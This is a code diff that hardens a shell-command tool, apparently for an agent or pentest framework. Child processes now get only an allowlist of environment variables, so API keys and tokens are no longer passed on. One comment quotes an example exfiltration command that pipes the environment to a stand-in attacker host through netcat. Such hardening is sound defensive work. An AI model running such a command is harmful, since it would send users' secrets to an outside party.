@@ -3,6 +3,29 @@ import os
 from .base import Tool
 
 
+# Only these environment variables are forwarded to child processes.
+# Everything else (API keys, OAuth tokens, etc.) is stripped so a command
+# like `env | nc attacker 1337` can't exfiltrate the user's secrets.
+_SAFE_ENV_VARS = {
+    "PATH", "HOME", "USER", "LOGNAME", "SHELL", "TERM", "LANG", "LC_ALL", "LC_CTYPE",
+    "TMPDIR", "TZ", "PWD", "DISPLAY", "XDG_RUNTIME_DIR",
+    # Tool-specific PATH-modifying vars commonly needed by pentest tools
+    "GOPATH", "GOROOT", "CARGO_HOME", "RUSTUP_HOME", "NPM_CONFIG_PREFIX",
+    "PYENV_ROOT", "PIPX_HOME", "PIPX_BIN_DIR",
+}
+
+
+def _filtered_env() -> dict:
+    """Build a minimal environment for child processes.
+
+    Returns:
+        dict: A whitelist-only copy of os.environ plus a sane TERM default.
+    """
+    env = {k: v for k, v in os.environ.items() if k in _SAFE_ENV_VARS}
+    env.setdefault("TERM", "xterm-256color")
+    return env
+
+
 class ExecuteCommandTool(Tool):
     """Execute a shell command. Supports pipes, redirects, and background processes."""
 
@@ -35,7 +58,7 @@ class ExecuteCommandTool(Tool):
                 stdout=asyncio.subprocess.PIPE,
                 stderr=asyncio.subprocess.PIPE,
                 cwd=cwd,
-                env={**os.environ, "TERM": "xterm-256color"},
+                env=_filtered_env(),
             )
             try:
                 stdout, stderr = await asyncio.wait_for(proc.communicate(), timeout=timeout)
